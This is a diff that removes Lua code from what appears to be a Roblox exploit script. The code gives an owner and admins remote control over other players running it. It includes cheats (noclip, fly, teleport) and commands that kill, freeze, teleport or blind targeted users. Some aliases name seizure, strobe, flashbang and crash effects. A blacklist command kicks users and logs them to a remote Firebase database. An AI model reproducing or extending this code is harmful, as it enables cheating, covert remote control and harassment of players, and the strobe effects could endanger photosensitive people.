-            if hg then hg:Destroy() end
-        end
-    end
-
-    local function clearPinkify()
-        pcall(function()
-            if Lighting:FindFirstChild("IsaevaPinkCC") then Lighting.IsaevaPinkCC:Destroy() end
-            if Lighting:FindFirstChild("IsaevaPinkAtmos") then Lighting.IsaevaPinkAtmos:Destroy() end
-        end)
-        Lighting.Ambient = Color3.fromRGB(127, 127, 127)
-        Lighting.OutdoorAmbient = Color3.fromRGB(127, 127, 127)
-        Lighting.FogEnd = 100000
-
-        for _, parentObj in ipairs(getGuiContainers()) do
-            local existingPink = parentObj:FindFirstChild("IsaevaPinkOverlay")
-            if existingPink then existingPink:Destroy() end
-        end
-
-        for part, orig in pairs(savedWorldParts) do
-            if part and part.Parent then
-                pcall(function()
-                    part.Color = orig.Color
-                    part.Material = orig.Material
-                end)
-            end
-        end
-        savedWorldParts = {}
-    end
-
-    local function clearPinkChar()
-        if activeRainbowCharConnection then
-            activeRainbowCharConnection:Disconnect()
-            activeRainbowCharConnection = nil
-        end
-        for part, orig in pairs(savedCharColors) do
-            if part and part.Parent then
-                pcall(function()
-                    part.Color = orig.Color
-                    part.Material = orig.Material
-                end)
-            end
-        end
-        savedCharColors = {}
-    end
-
-    local function clearClone()
-        if activeCloneModel then
-            pcall(function() activeCloneModel:Destroy() end)
-            activeCloneModel = nil
-        end
-    end
-
-    local function clearMatrix()
-        if activeMatrixConnection then
-            activeMatrixConnection:Disconnect()
-            activeMatrixConnection = nil
-        end
-        if activeMatrixGui then
-            pcall(function() activeMatrixGui:Destroy() end)
-            activeMatrixGui = nil
-        end
-    end
-
-    local function clearShake()
-        if activeShakeConnection then
-            activeShakeConnection:Disconnect()
-            activeShakeConnection = nil
-        end
-    end
-
-    local function clearFloat()
-        if activeFloatConnection then
-            activeFloatConnection:Disconnect()
-            activeFloatConnection = nil
-        end
-        if activeFloatPart then
-            pcall(function() activeFloatPart:Destroy() end)
-            activeFloatPart = nil
-        end
-    end
-
-    local function clearFly()
-        if activeFlyConnection then
-            activeFlyConnection:Disconnect()
-            activeFlyConnection = nil
-        end
-        if activeFlyBV then
-            pcall(function() activeFlyBV:Destroy() end)
-            activeFlyBV = nil
-        end
-        if activeFlyBG then
-            pcall(function() activeFlyBG:Destroy() end)
-            activeFlyBG = nil
-        end
-        local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
-        if hum then hum.PlatformStand = false end
-    end
-
-    local function setFlag(attrName, state)
-        LocalClient:SetAttribute(attrName, state)
-    end
-
-    local function getFlag(attrName)
-        return LocalClient:GetAttribute(attrName) == true
-    end
-
-    local silentBox = nil
-    local mobileToggleFrame = nil
-    local mobileBarHolder = nil
-    local mobileBarBox = nil
-
-    local function setMobileBarVisible(state)
-        if mobileBarHolder then
-            mobileBarHolder.Visible = state
-        end
-        if mobileBarBox then
-            mobileBarBox.Visible = state
-            if state then
-                task.defer(function()
-                    pcall(function() mobileBarBox:CaptureFocus() end)
-                end)
-            else
-                pcall(function() mobileBarBox:ReleaseFocus() end)
-            end
-        end
-    end
-
-    local function setMobileToggleVisible(state)
-        if mobileToggleFrame then
-            mobileToggleFrame.Visible = state
-        end
-        if not state then
-            setMobileBarVisible(false)
-        end
-    end
-
-    local function makeDraggable(frameObj, dragHandleObj)
-        local handle = dragHandleObj or frameObj
-        local dragging = false
-        local dragInput = nil
-        local dragStart = Vector2.zero
-        local startPos = frameObj.Position
-
-        handle.InputBegan:Connect(function(input)
-            if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-                dragging = true
-                dragStart = Vector2.new(input.Position.X, input.Position.Y)
-                startPos = frameObj.Position
-                dragInput = input
-
-                input.Changed:Connect(function()
-                    if input.UserInputState == Enum.UserInputState.End then
-                        dragging = false
-                    end
-                end)
-            end
-        end)
-
-        handle.InputChanged:Connect(function(input)
-            if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
-                dragInput = input
-            end
-        end)
-
-        UserInputService.InputChanged:Connect(function(input)
-            if dragging and input == dragInput then
-                local delta = Vector2.new(input.Position.X, input.Position.Y) - dragStart
-                frameObj.Position = UDim2.new(
-                    startPos.X.Scale,
-                    startPos.X.Offset + delta.X,
-                    startPos.Y.Scale,
-                    startPos.Y.Offset + delta.Y
-                )
-            end
-        end)
-    end
-
-    local CMD_ALIASES = {
-        gc = "givecmd", cmdgiver = "givecmd", giveperms = "givecmd", cmd = "givecmd", gcmd = "givecmd",
-        goa = "giveothers", giveoa = "giveothers", giveothersaccess = "giveothers",
-        roa = "removeothers", takeoa = "removeothers", removeothersaccess = "removeothers",
-        rc = "removecmd", takecmd = "removecmd", unadmin = "removecmd",
-        bl = "blacklist", ban = "blacklist",
-        ubl = "unblacklist", wl = "whitelist", unban = "whitelist",
-        cbl = "clearblacklist", wla = "whitelistall", ubla = "unblacklistall",
-        cb = "cmdbar", mbar = "mobilebar", mobilebar = "mobilebar",
-        ul = "unload",
-        itp = "instanttp", igoto = "instanttp",
-        rtp = "resettp", rgoto = "resettp", goto = "instanttp", tp = "instanttp",
-        vw = "view", spec = "view", spectate = "view",
-        uvw = "unview", unspec = "unview", unspectate = "unview",
-        nc = "noclip",
-        cl = "clip",
-        fl = "fly",
-        ufl = "unfly",
-        orb = "orbit",
-        uorb = "unorbit",
-        sb = "sbring", serverbring = "sbring", sjoin = "sbring",
-        ibr = "instantbring", ibring = "instantbring",
-        rbr = "resetbring", rbring = "resetbring", bring = "resetbring",
-        fr = "freeze",
-        ufr = "unfreeze",
-        jl = "jail",
-        ujl = "unjail",
-        jc = "jumpcmd", jcmd = "jumpcmd",
-        nj = "nojump",
-        unj = "unnojump",
-        uinv = "uninvert", unrev = "uninvert", rev = "invert", reverse = "invert",
-        tr = "trip",
-        utr = "untrip",
-        flt = "float",
-        uflt = "unfloat",
-        lg = "lowgrav", moon = "lowgrav",
-        invis = "invisible", iv = "invisible",
-        vis = "visible", v = "visible",
-        hl = "headless",
-        uhl = "unheadless",
-        st = "striptools", notools = "striptools",
-        sp = "spin",
-        usp = "unspin",
-        flg = "fling",
-        vd = "void",
-        kl = "kill",
-        lkl = "loopkill",
-        ulkl = "unloopkill",
-        fol = "follow", f = "follow",
-        ufol = "unfollow", uf = "unfollow",
-        pb = "piggyback", pbon = "piggyback", puton = "piggyback",
-        upb = "unpiggyback", upbon = "unpiggyback",
-        ipb = "instantpiggyback", ipbon = "instantpiggyback",
-        rpb = "resetpiggyback", rpbon = "resetpiggyback",
-        bld = "blind", fb = "flashbang", flashbang = "flashbang",
-        ubld = "unblind", ufb = "unblind",
-        dsc = "disco",
-        udsc = "undisco",
-        sz = "seizure", str = "strobe", strobe = "strobe",
-        usz = "unseizure", ustr = "unstrobe", unstrobe = "unstrobe",
-        hui = "hideui",
-        sui = "showui",
-        mt = "mute",
-        fp = "firstperson", fps = "firstperson",
-        ufp = "unfirstperson", ufps = "unfirstperson",
-        hr = "horror",
-        uhr = "unhorror",
-        pk = "pinkify", pw = "pinkworld", pinkworld = "pinkworld",
-        upk = "unpinkify", upw = "unpinkworld", unpinkworld = "unpinkworld",
-        ps = "pinkscreen",
-        ups = "unpinkscreen",
-        pc = "pinkchar", barbie = "pinkchar",
-        upc = "unpinkchar", unbarbie = "unpinkchar",
-        pn = "pinkneon",
-        upn = "unpinkneon",
-        rcr = "rainbowchar", rgb = "rainbowchar", rgbchar = "rainbowchar",
-        urcr = "unrainbowchar", urgb = "unrainbowchar", unrgbchar = "unrainbowchar",
-        cln = "clone",
-        ucln = "unclone",
-        mtrx = "matrix",
-        umtrx = "unmatrix",
-        eq = "earthquake", sh = "shake", shake = "shake",
-        ueq = "unearthquake", ush = "unshake", unshake = "unshake",
-        cr = "crash",
-    }
-
-    local function normalizeCmd(rawCmd)
-        local c = string.lower(tostring(rawCmd or ""))
-        return CMD_ALIASES[c] or c
-    end
-
-    local function executeCommand(senderUserId, activeCmd, targetNameQuery, commandArgs)
-        local senderIdNum = tonumber(senderUserId)
-        if not senderIdNum or not isUserAdmin(senderIdNum) then return end
-
-        commandArgs = type(commandArgs) == "table" and commandArgs or {}
-        activeCmd = normalizeCmd(activeCmd)
-        targetNameQuery = tostring(targetNameQuery or "")
-
-        if activeCmd == "giveothers" then
-            task.spawn(function()
-                local targetId = resolveUserId(targetNameQuery)
-                if not targetId then return end
-                if targetId == OWNER_ID or BASE_ADMIN_IDS[targetId] then return end
-
-                local durArg = string.lower(tostring(commandArgs[3] or ""))
-                local seconds = nil
-                if durArg == "" or durArg == "perm" or durArg == "perma" or durArg == "permanent" or durArg == "inf" then
-                    seconds = -1
-                else
-                    local numPart, unitPart = string.match(durArg, "^(%d+%.?%d*)(%a*)$")
-                    local n = tonumber(numPart)
-                    if n and n > 0 then
-                        if unitPart == "m" or unitPart == "min" or unitPart == "mins" then
-                            seconds = n * 60
-                        elseif unitPart == "h" or unitPart == "hr" or unitPart == "hrs" then
-                            seconds = n * 3600
-                        else
-                            seconds = n
-                        end
-                    end
-                end
-
-                if seconds then
-                    tempOthersAccess[targetId] = (seconds == -1) and -1 or (os.time() + seconds)
-                    pcall(function()
-                        FirebaseCall("PUT", "/othersAccess/" .. tostring(targetId), {
-                            exp = tempOthersAccess[targetId],
-                            by = LocalClient.UserId,
-                        })
-                    end)
-                end
-            end)
-            return
-        end
-
-        if activeCmd == "removeothers" then
-            task.spawn(function()
-                local targetId = resolveUserId(targetNameQuery)
-                if not targetId then return end
-                tempOthersAccess[targetId] = nil
-                pcall(function()
-                    FirebaseCall("DELETE", "/othersAccess/" .. tostring(targetId))
-                end)
-            end)
-            return
-        end
-
-        if activeCmd == "givecmd" then
-            task.spawn(function()
-                local targetId = resolveUserId(targetNameQuery)
-                if not targetId then return end
-                if targetId == OWNER_ID or BASE_ADMIN_IDS[targetId] then return end
-
-                local durArg = string.lower(tostring(commandArgs[3] or ""))
-                local seconds = nil
-                if durArg == "" or durArg == "perm" or durArg == "perma" or durArg == "permanent" or durArg == "inf" then
-                    seconds = -1
-                else
-                    local numPart, unitPart = string.match(durArg, "^(%d+%.?%d*)(%a*)$")
-                    local n = tonumber(numPart)
-                    if n and n > 0 then
-                        if unitPart == "m" or unitPart == "min" or unitPart == "mins" then
-                            seconds = n * 60
-                        elseif unitPart == "h" or unitPart == "hr" or unitPart == "hrs" then
-                            seconds = n * 3600
-                        else
-                            seconds = n
-                        end
-                    end
-                end
-
-                if seconds then
-                    tempAdminGrants[targetId] = (seconds == -1) and -1 or (os.time() + seconds)
-                end
-            end)
-            return
-        end
-
-        if activeCmd == "removecmd" then
-            task.spawn(function()
-                local targetId = resolveUserId(targetNameQuery)
-                if not targetId or targetId == OWNER_ID or BASE_ADMIN_IDS[targetId] then return end
-                tempAdminGrants[targetId] = nil
-            end)
-            return
-        end
-
-        if activeCmd == "blacklist" then
-            task.spawn(function()
-                local targetId, resolvedName = resolveUserId(targetNameQuery)
-                if targetId and not isUserAdmin(targetId) then
-                    local inServerPlr = PlayersService:GetPlayerByUserId(targetId)
-                    local dispName = inServerPlr and inServerPlr.DisplayName or resolvedName
-                    Blacklist[tostring(targetId)] = {
-                        admin = "Admin",
-                        name = resolvedName,
-                        displayName = dispName,
-                    }
-                    SaveBlacklist()
-                    pcall(function()
-                        FirebaseCall("PUT", "/blacklist/" .. tostring(targetId), Blacklist[tostring(targetId)])
-                    end)
-
-                    if inServerPlr then
-                        inServerPlr:Kick("\nBlacklisted\nBy Admin /isaveil to appeal")
-                    end
-                end
-            end)
-            return
-        end
-
-        if activeCmd == "unblacklist" or activeCmd == "whitelist" or activeCmd == "clearblacklist" or activeCmd == "whitelistall" or activeCmd == "unblacklistall" then
-            task.spawn(function()
-                if activeCmd == "clearblacklist" or activeCmd == "whitelistall" or activeCmd == "unblacklistall" then
-                    ClearAllBlacklist()
-                    return
-                end
-                local fullQuery = targetNameQuery
-                if #commandArgs > 2 then
-                    local extra = {}
-                    for i = 2, #commandArgs do
-                        table.insert(extra, commandArgs[i])
-                    end
-                    fullQuery = table.concat(extra, " ")
-                end
-                removeFromBlacklistByQuery(fullQuery)
-            end)
-            return
-        end
-
-        if activeCmd == "sbring" then
-            local destQuery = targetNameQuery
-            if destQuery == "" then
-                destQuery = tostring(senderIdNum)
-            end
-            if isTargeted(LocalClient, senderIdNum, destQuery) or tostring(LocalClient.UserId) == destQuery or senderIdNum == LocalClient.UserId then
-                if senderIdNum ~= LocalClient.UserId then
-                    joinTargetServer(destQuery, senderIdNum)
-                end
-            end
-            return
-        end
-
-        if senderIdNum == LocalClient.UserId and isUserAdmin(LocalClient.UserId) then
-            if activeCmd == "instanttp" or activeCmd == "resettp" then
-                local targetPlr = findFirstPlayer(targetNameQuery)
-                if targetPlr and targetPlr ~= LocalClient then
-                    local targetRoot = targetPlr.Character and targetPlr.Character:FindFirstChild("HumanoidRootPart")
-                    if targetRoot and LocalClient.Character then
-                        local destCF = targetRoot.CFrame * CFrame.new(0, 2, 3)
-                        if activeCmd == "instanttp" then
-                            instantTeleport(LocalClient.Character, destCF)
-                        else
-                            resetTeleport(LocalClient.Character, destCF)
-                        end
-                    end
-                end
-                return
-            elseif activeCmd == "view" then
-                local targetPlr = findFirstPlayer(targetNameQuery)
-                if targetPlr and targetPlr.Character then
-                    local hum = targetPlr.Character:FindFirstChildOfClass("Humanoid")
-                    if hum and workspace.CurrentCamera then
-                        workspace.CurrentCamera.CameraSubject = hum
-                    end
-                end
-                return
-            elseif activeCmd == "unview" then
-                local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
-                if hum and workspace.CurrentCamera then
-                    workspace.CurrentCamera.CameraSubject = hum
-                end
-                return
-            elseif activeCmd == "noclip" then
-                if activeNoclipConnection then activeNoclipConnection:Disconnect() end
-                activeNoclipConnection = RunService.Stepped:Connect(function()
-                    if LocalClient.Character then
-                        for _, part in ipairs(LocalClient.Character:GetDescendants()) do
-                            if part:IsA("BasePart") and part.CanCollide then
-                                part.CanCollide = false
-                            end
-                        end
-                    end
-                end)
-                return
-            elseif activeCmd == "clip" then
-                if activeNoclipConnection then
-                    activeNoclipConnection:Disconnect()
-                    activeNoclipConnection = nil
-                end
-                return
-            elseif activeCmd == "fly" then
-                clearFly()
-                local flySpeed = tonumber(targetNameQuery) or tonumber(commandArgs[3]) or 60
-                local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
-                local hum = LocalClient.Character and LocalClient.Character:FindFirstChildOfClass("Humanoid")
-                if root and hum then
-                    hum.PlatformStand = true
-                    local bg = Instance.new("BodyGyro", root)
-                    bg.P = 90000
-                    bg.MaxTorque = Vector3.new(9e9, 9e9, 9e9)
-                    bg.CFrame = root.CFrame
-                    activeFlyBG = bg
-
-                    local bv = Instance.new("BodyVelocity", root)
-                    bv.Velocity = Vector3.zero
-                    bv.MaxForce = Vector3.new(9e9, 9e9, 9e9)
-                    activeFlyBV = bv
-
-                    activeFlyConnection = RunService.RenderStepped:Connect(function()
-                        local cam = workspace.CurrentCamera
-                        if not root or not root.Parent or not cam then
-                            clearFly()
-                            return
-                        end
-                        local moveDir = Vector3.zero
-                        if UserInputService:IsKeyDown(Enum.KeyCode.W) then moveDir = moveDir + cam.CFrame.LookVector end
-                        if UserInputService:IsKeyDown(Enum.KeyCode.S) then moveDir = moveDir - cam.CFrame.LookVector end
-                        if UserInputService:IsKeyDown(Enum.KeyCode.A) then moveDir = moveDir - cam.CFrame.RightVector end
-                        if UserInputService:IsKeyDown(Enum.KeyCode.D) then moveDir = moveDir + cam.CFrame.RightVector end
-                        if UserInputService:IsKeyDown(Enum.KeyCode.Space) then moveDir = moveDir + Vector3.new(0, 1, 0) end
-                        if UserInputService:IsKeyDown(Enum.KeyCode.LeftControl) then moveDir = moveDir - Vector3.new(0, 1, 0) end
-                        if hum.MoveDirection.Magnitude > 0 then
-                            moveDir = moveDir + Vector3.new(hum.MoveDirection.X, 0, hum.MoveDirection.Z)
-                        end
-
-                        if moveDir.Magnitude > 0 then
-                            bv.Velocity = moveDir.Unit * flySpeed
-                        else
-                            bv.Velocity = Vector3.zero
-                        end
-                        bg.CFrame = cam.CFrame
-                    end)
-                end
-                return
-            elseif activeCmd == "unfly" then
-                clearFly()
-                return
-            elseif activeCmd == "orbit" then
-                local targetPlr = findFirstPlayer(targetNameQuery)
-                if targetPlr and targetPlr ~= LocalClient then
-                    if activeOrbitConnection then
-                        activeOrbitConnection:Disconnect()
-                        activeOrbitConnection = nil
-                    end
-                    local angle, radius, speed = 0, 6, 4
-                    activeOrbitConnection = RunService.Heartbeat:Connect(function(dt)
-                        local myRoot = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
-                        local targetRoot = targetPlr.Character and targetPlr.Character:FindFirstChild("HumanoidRootPart")
-                        if myRoot and targetRoot then
-                            angle = angle + (speed * dt)
-                            local offset = Vector3.new(math.cos(angle) * radius, 1, math.sin(angle) * radius)
-                            myRoot.AssemblyLinearVelocity = Vector3.zero
-                            myRoot.CFrame = CFrame.new(targetRoot.Position + offset, targetRoot.Position)
-                        else
-                            if activeOrbitConnection then
-                                activeOrbitConnection:Disconnect()
-                                activeOrbitConnection = nil
-                            end
-                        end
-                    end)
-                end
-                return
-            elseif activeCmd == "unorbit" then
-                if activeOrbitConnection then
-                    activeOrbitConnection:Disconnect()
-                    activeOrbitConnection = nil
-                end
-                return
-            end
-        end
-
-        if activeCmd == "piggyback" or activeCmd == "instantpiggyback" or activeCmd == "resetpiggyback" then
-            local riderQuery = targetNameQuery
-            local carrierQuery = commandArgs[3] or "me"
-            if string.lower(commandArgs[3] or "") == "to" and commandArgs[4] then
-                carrierQuery = commandArgs[4]
-            end
-
-            if isTargeted(LocalClient, senderIdNum, riderQuery) then
-                local carrierRoot, carrierPlr = getAnchorRoot(carrierQuery, senderIdNum)
-                if carrierRoot and carrierPlr and carrierPlr ~= LocalClient then
-                    local backpack = LocalClient:FindFirstChildOfClass("Backpack")
-                    if backpack then
-                        for _, item in ipairs(backpack:GetChildren()) do
-                            item:Destroy()
-                        end
-                    end
-                    local char = LocalClient.Character
-                    if char then
-                        for _, item in ipairs(char:GetChildren()) do
-                            if item:IsA("Tool") then item:Destroy() end
-                        end
-                    end
-
-                    local function startPiggyLoop()
-                        if activePiggybackConnection then activePiggybackConnection:Disconnect() end
-                        activePiggybackConnection = RunService.Heartbeat:Connect(function()
-                            local myRoot = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
-                            local cRoot = carrierPlr.Character and carrierPlr.Character:FindFirstChild("HumanoidRootPart")
-                            if myRoot and cRoot then
-                                myRoot.AssemblyLinearVelocity = Vector3.zero
-                                myRoot.CFrame = cRoot.CFrame * CFrame.new(0, 2.5, 0.5)
-                            else
-                                if activePiggybackConnection then
-                                    activePiggybackConnection:Disconnect()
-                                    activePiggybackConnection = nil
-                                end
-                            end
-                        end)
-                    end
-
-                    if activeCmd == "resetpiggyback" and char then
-                        local myHum = char:FindFirstChildOfClass("Humanoid")
-                        if myHum then myHum.Health = 0 end
-                        local newChar = LocalClient.CharacterAdded:Wait()
-                        local newRoot = newChar:WaitForChild("HumanoidRootPart", 5)
-                        local cRoot = carrierPlr.Character and carrierPlr.Character:FindFirstChild("HumanoidRootPart")
-                        if newRoot and cRoot then
-                            instantTeleport(newChar, cRoot.CFrame * CFrame.new(0, 2.5, 0.5))
-                        end
-                        startPiggyLoop()
-                    else
-                        if char then
-                            local cRoot = carrierPlr.Character and carrierPlr.Character:FindFirstChild("HumanoidRootPart")
-                            if cRoot then
-                                instantTeleport(char, cRoot.CFrame * CFrame.new(0, 2.5, 0.5))
-                            end
-                        end
-                        startPiggyLoop()
-                    end
-                end
-            end
-            return
-        end
-
-        if activeCmd == "unpiggyback" then
-            if isTargeted(LocalClient, senderIdNum, targetNameQuery) then
-                if activePiggybackConnection then
-                    activePiggybackConnection:Disconnect()
-                    activePiggybackConnection = nil
-                end
-            end
-            return
-        end
-
-        if activeCmd == "instantbring" or activeCmd == "resetbring" then
-            local moverQuery = targetNameQuery
-            local anchorQuery = commandArgs[3] or "me"
-            if string.lower(commandArgs[3] or "") == "to" and commandArgs[4] then
-                anchorQuery = commandArgs[4]
-            end
-
-            if isTargeted(LocalClient, senderIdNum, moverQuery) then
-                local anchorRoot, anchorPlr = getAnchorRoot(anchorQuery, senderIdNum)
-                if anchorRoot and anchorPlr and anchorPlr ~= LocalClient and LocalClient.Character then
-                    local destCF = anchorRoot.CFrame * CFrame.new(0, 1, -3.5)
-                    if activeCmd == "instantbring" then
-                        instantTeleport(LocalClient.Character, destCF)
-                    else
-                        resetTeleport(LocalClient.Character, destCF)
-                    end
-                end
-            end
-            return
-        end
-
-        if not isTargeted(LocalClient, senderIdNum, targetNameQuery) then
-            return
-        end
-
-        if activeCmd == "pinkify" or activeCmd == "pinkworld" then
-            clearPinkify()
-            Lighting.Ambient = Color3.fromRGB(255, 130, 200)
-            Lighting.OutdoorAmbient = Color3.fromRGB(255, 150, 210)
-            Lighting.FogColor = Color3.fromRGB(255, 165, 220)
-            Lighting.FogStart = 15
-            Lighting.FogEnd = 220
-
-            pcall(function()
-                local cc = Instance.new("ColorCorrectionEffect", Lighting)
-                cc.Name = "IsaevaPinkCC"
-                cc.TintColor = Color3.fromRGB(255, 140, 215)
-                cc.Saturation = 0.45
-                cc.Contrast = 0.15
-
-                local atmos = Instance.new("Atmosphere", Lighting)
-                atmos.Name = "IsaevaPinkAtmos"
-                atmos.Density = 0.35
-                atmos.Color = Color3.fromRGB(255, 145, 215)
-                atmos.Decay = Color3.fromRGB(235, 90, 180)
-                atmos.Haze = 2.5
-            end)
-
-            local shades = {
-                Color3.fromRGB(255, 105, 180),
-                Color3.fromRGB(255, 150, 205),
-                Color3.fromRGB(255, 182, 222),
-                Color3.fromRGB(245, 90, 175),
-            }
-            for _, obj in ipairs(workspace:GetDescendants()) do
-                if obj:IsA("BasePart") and not obj:IsDescendantOf(LocalClient.Character or workspace) then
-                    local isPlayerPart = false
-                    for _, p in ipairs(PlayersService:GetPlayers()) do
-                        if p.Character and obj:IsDescendantOf(p.Character) then
-                            isPlayerPart = true
-                            break
-                        end
-                    end
-                    if not isPlayerPart then
-                        savedWorldParts[obj] = { Color = obj.Color, Material = obj.Material }
-                        obj.Color = shades[math.random(1, #shades)]
-                        if activeCmd == "pinkworld" then
-                            obj.Material = Enum.Material.SmoothPlastic
-                        end
-                    end
-                end
-            end
-        elseif activeCmd == "unpinkify" or activeCmd == "unpinkworld" then
-            clearPinkify()
-        elseif activeCmd == "pinkscreen" then
-            for _, parentObj in ipairs(getGuiContainers()) do
-                if not parentObj:FindFirstChild("IsaevaPinkOverlay") then
-                    local gui = Instance.new("ScreenGui")
-                    gui.Name = "IsaevaPinkOverlay"
-                    gui.IgnoreGuiInset = true
-                    gui.ResetOnSpawn = false
-                    gui.DisplayOrder = 2147483640
-
-                    local tint = Instance.new("Frame")
-                    tint.Size = UDim2.new(1, 0, 1, 0)
-                    tint.BackgroundColor3 = Color3.fromRGB(255, 105, 185)
-                    tint.BackgroundTransparency = 0.42
-                    tint.BorderSizePixel = 0
-                    tint.Parent = gui
-
-                    local banner = Instance.new("TextLabel")
-                    banner.Size = UDim2.new(1, 0, 0, 44)
-                    banner.Position = UDim2.new(0, 0, 0.08, 0)
-                    banner.BackgroundTransparency = 1
-                    banner.Text = "PINKIFIED"
-                    banner.TextColor3 = Color3.fromRGB(255, 255, 255)
-                    banner.Font = Enum.Font.GothamBlack
-                    banner.TextSize = 26
-                    banner.Parent = gui
-
-                    local stroke = Instance.new("UIStroke")
-                    stroke.Color = Color3.fromRGB(215, 35, 135)
-                    stroke.Thickness = 2
-                    stroke.Parent = banner
-
-                    gui.Parent = parentObj
-                end
-            end
-        elseif activeCmd == "unpinkscreen" then
-            for _, parentObj in ipairs(getGuiContainers()) do
-                local existing = parentObj:FindFirstChild("IsaevaPinkOverlay")
-                if existing then existing:Destroy() end
-            end
-        elseif activeCmd == "pinkchar" then
-            clearPinkChar()
-            local char = LocalClient.Character
-            if char then
-                for _, item in ipairs(char:GetDescendants()) do
-                    if item:IsA("BasePart") then
-                        savedCharColors[item] = { Color = item.Color, Material = item.Material }
-                        item.Color = Color3.fromRGB(255, 110, 190)
-                        item.Material = Enum.Material.Neon
-                    elseif item:IsA("Shirt") or item:IsA("Pants") or item:IsA("ShirtGraphic") then
-                        item:Destroy()
-                    end
-                end
-                local sparkles = Instance.new("Sparkles")
-                sparkles.Name = "IsaevaPinkSparkles"
-                sparkles.SparkleColor = Color3.fromRGB(255, 105, 195)
-                local root = char:FindFirstChild("HumanoidRootPart")
-                if root then sparkles.Parent = root end
-            end
-        elseif activeCmd == "unpinkchar" then
-            clearPinkChar()
-            local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
-            local sp = root and root:FindFirstChild("IsaevaPinkSparkles")
-            if sp then sp:Destroy() end
-        elseif activeCmd == "pinkneon" then
-            local char = LocalClient.Character
-            if char then
-                local root = char:FindFirstChild("HumanoidRootPart")
-                if root then
-                    local existing = root:FindFirstChild("IsaevaPinkLight")
-                    if existing then existing:Destroy() end
-                    local light = Instance.new("PointLight")
-                    light.Name = "IsaevaPinkLight"
-                    light.Color = Color3.fromRGB(255, 80, 185)
-                    light.Range = 28
-                    light.Brightness = 4
-                    light.Parent = root
-                end
-            end
-        elseif activeCmd == "unpinkneon" then
-            local root = LocalClient.Character and LocalClient.Character:FindFirstChild("HumanoidRootPart")
-            local light = root and root:FindFirstChild("IsaevaPinkLight")
-            if light then light:Destroy() end
-        elseif activeCmd == "rainbowchar" then
-            clearPinkChar()
-            local char = LocalClient.Character
-            if char then
-                for _, item in ipairs(char:GetDescendants()) do
-                    if item:IsA("BasePart") and item.Name ~= "HumanoidRootPart" then
-                        savedCharColors[item] = { Color = item.Color, Material = item.Material }
-                        item.Material = Enum.Material.Neon
-                    end
-                end
-                local hue = 0
-                activeRainbowCharConnection = RunService.Heartbeat:Connect(function(dt)
-                    hue = (hue + dt * 0.5) % 1
-                    local c = Color3.fromHSV(hue, 0.9, 1)
-                    for part in pairs(savedCharColors) do
-                        if part and part.Parent then
-                            part.Color = c
-                        end
-                    end
-                end)
-            end
-        elseif activeCmd == "unrainbowchar" then
-            clearPinkChar()
-        elseif activeCmd == "clone" then
-            clearClone()
-            local char = LocalClient.Character
-            if char then
-                char.Archivable = true
-                local dupe = char:Clone()
-                dupe.Name = LocalClient.Name .. "_Clone"
-                for _, d in ipairs(dupe:GetDescendants()) do
-                    if d:IsA("BaseScript") then d:Destroy() end
-                    if d:IsA("BasePart") then d.Anchored = true end
-                end
-                local root = char:FindFirstChild("HumanoidRootPart")
-                if root then
-                    dupe:PivotTo(root.CFrame * CFrame.new(3.5, 0, 0))
-                end
-                dupe.Parent = workspace
-                activeCloneModel = dupe
-            end
-        elseif activeCmd == "unclone" then
-            clearClone()
-        elseif activeCmd == "matrix" then
-            clearMatrix()
-            local parentObj = getPrimaryGuiContainer()
-            if parentObj then
-                local gui = Instance.new("ScreenGui")
-                gui.Name = "IsaevaMatrixGui"
-                gui.IgnoreGuiInset = true
-                gui.DisplayOrder = 2147483642
-                gui.Parent = parentObj
-                activeMatrixGui = gui
-
-                local bg = Instance.new("Frame", gui)
-                bg.Size = UDim2.new(1, 0, 1, 0)
-                bg.BackgroundColor3 = Color3.fromRGB(0, 12, 4)
-                bg.BackgroundTransparency = 0.35
-                bg.BorderSizePixel = 0
-
-                local cols = {}
-                for i = 1, 22 do
-                    local lbl = Instance.new("TextLabel", bg)
-                    lbl.Size = UDim2.new(0, 24, 1, 0)
-                    lbl.Position = UDim2.new((i - 1) / 22, 0, math.random(-100, 0) / 100, 0)
-                    lbl.BackgroundTransparency = 1
-                    lbl.TextColor3 = Color3.fromRGB(40, 255, 100)
-                    lbl.Font = Enum.Font.Code
-                    lbl.TextSize = 16
-                    lbl.Text = "0\n1\n1\n0\n1\n0\n1\n1\n0\n1\n0\n1\n0\n1\n1\n0"
-                    table.insert(cols, lbl)
-                end
-
-                activeMatrixConnection = RunService.RenderStepped:Connect(function(dt)
-                    for _, lbl in ipairs(cols) do
-                        local y = lbl.Position.Y.Scale + (dt * 0.55)
-                        if y > 1 then y = -0.8 end
-                        lbl.Position = UDim2.new(lbl.Position.X.Scale, 0, y, 0)
-                    end
-                end)
-            end
-        elseif activeCmd == "unmatrix" then
-            clearMatrix()
-        elseif activeCmd == "earthquake" or activeCmd == "shake" then
-            clearShake()
-            local intensity = tonumber(commandArgs[3]) or 0.6
-            activeShakeConnection = RunService.RenderStepped:Connect(function()
-                local cam = workspace.CurrentCamera
-                if cam then
-                    local offset = Vector3.new(
-                        (math.random() - 0.5) * intensity,
-                        (math.random() - 0.5) * intensity,
-                        (math.random() - 0.5) * intensity
-                    )
-                    cam.CFrame = cam.CFrame * CFrame.new(offset)
-                end
-            end)
-        elseif activeCmd == "unearthquake" or activeCmd == "unshake" then
-            clearShake()
-        elseif activeCmd == "day" then
-            Lighting.ClockTime = 14
-        elseif activeCmd == "night" then
-            Lighting.ClockTime = 0
-        elseif activeCmd == "sunset" then
-            Lighting.ClockTime = 18.2
-        elseif activeCmd == "lowgrav" then
-            workspace.Gravity = 35
-        elseif activeCmd == "freeze" then
-            setFlag("IsaevaFreeze", true)
-            task.spawn(function()
-                while getFlag("IsaevaFreeze") do
-                    local char = LocalClient.Character
-                    local root = char and char:FindFirstChild("HumanoidRootPart")
-                    if root then
-                        root.Anchored = true
-                        root.AssemblyLinearVelocity = Vector3.zero
-                        root.AssemblyAngularVelocity = Vector3.zero
-                    end
-                    RunService.Heartbeat:Wait()
-                end
-            end)
-        elseif activeCmd == "unfreeze" then
